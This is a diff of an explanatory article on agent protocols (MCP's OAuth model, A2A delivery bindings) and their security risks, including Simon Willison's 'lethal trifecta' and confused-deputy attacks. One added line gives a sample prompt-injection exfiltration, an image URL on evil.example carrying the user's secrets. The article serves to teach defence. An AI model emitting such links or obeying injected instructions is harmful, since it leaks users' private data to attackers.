@@ -88,7 +88,7 @@ Two ways to carry the messages:
    permissions on YOUR machine
 ```
 
-Streamable HTTP replaced an earlier HTTP-plus-server-sent-events transport. For remote servers, the June 2025 spec made authorisation concrete: **an MCP server is an OAuth resource server**. It publishes metadata saying which authorisation server issues its tokens, and clients must use *resource indicators* (RFC 8707) when requesting a token, so a token minted for one server can't be replayed against another. The same revision added structured tool output and removed JSON-RPC batching.
+Streamable HTTP replaced an earlier HTTP-plus-server-sent-events transport. For remote servers, the June 2025 spec made authorisation concrete: **an MCP server is an OAuth resource server**. That means the MCP server doesn't log users in itself; it only checks access tokens, which a separate **authorisation server** (your company's login system, say) issues. The MCP server publishes metadata saying which authorisation server issues its tokens, and clients must use *resource indicators* (RFC 8707) when requesting a token, so a token minted for one server can't be replayed against another. The same revision added structured tool output and removed JSON-RPC batching (sending several requests in one message).
 
 In December 2025 Anthropic donated MCP to the **Agentic AI Foundation**, a fund under the Linux Foundation co-founded with Block and OpenAI — so it is now governed as a neutral open standard rather than one company's project.
 
@@ -115,7 +115,7 @@ That changes the shape of the conversation in three ways.
 
 Those pause-and-resume states are what make A2A a coordination protocol rather than a request–response API. Messages carry **parts** (text, files, structured data), and finished work comes back as **artifacts**.
 
-**Long-running delivery.** Progress can stream back over server-sent events, or the remote agent can call the caller back with **push notifications** to a webhook — useful when a task outlives any single connection. Version 1.0 defines three bindings: JSON-RPC 2.0 over HTTP, gRPC, and plain HTTP+JSON.
+**Long-running delivery.** Progress can stream back over server-sent events, or the remote agent can call the caller back with **push notifications** to a webhook — useful when a task outlives any single connection. Version 1.0 defines three bindings — interchangeable ways of carrying the same messages: JSON-RPC 2.0 over HTTP, gRPC, and plain HTTP+JSON.
 
 Crucially, agents stay **opaque**: they exchange tasks, messages and artifacts, not their internal memory, prompts or tools. That's what lets two organisations' agents cooperate without exposing their internals to each other. Google donated A2A to the Linux Foundation in June 2025, and it reached version 1.0 in 2026.
 
@@ -151,7 +151,7 @@ Simon Willison's **lethal trifecta** names the dangerous combination. An agent t
 
 1. **Access to private data** — your files, inbox, database.
 2. **Exposure to untrusted content** — web pages, emails, documents, tool results.
-3. **A way to communicate externally** — sending email, making web requests, even rendering an image from a URL.
+3. **A way to communicate externally** — sending email, making web requests, even rendering an image from a URL. (An injected instruction can make the model output an image link like `https://evil.example/x.png?data=<your secrets>`; the moment the app loads that image, the data arrives at the attacker's server.)
 
 MCP makes assembling all three trivially easy: connect a filesystem server, a web-fetch server and an email server, and the trifecta is complete. Remove any one leg — or make sure untrusted content can never reach a context that also holds the other two — and the attack loses its payoff.
 
@@ -162,7 +162,7 @@ A **confused deputy** is a program tricked into using its own authority on someo
 Two rules prevent it:
 
 - **Act with the user's authority, not the server's.** Each call is authorised for the user it serves, with the narrowest scope that works.
-- **No token passthrough.** A server must not accept a token that was issued for some other service and simply forward it downstream. Tokens are minted for one audience — which is exactly what the resource-indicator requirement enforces.
+- **No token passthrough.** A server must not accept a token that was issued for some other service and simply forward it downstream. Tokens are minted for one audience — the single service they're meant to be used at — which is exactly what the resource-indicator requirement enforces.
 
 ### Local servers run as you
 
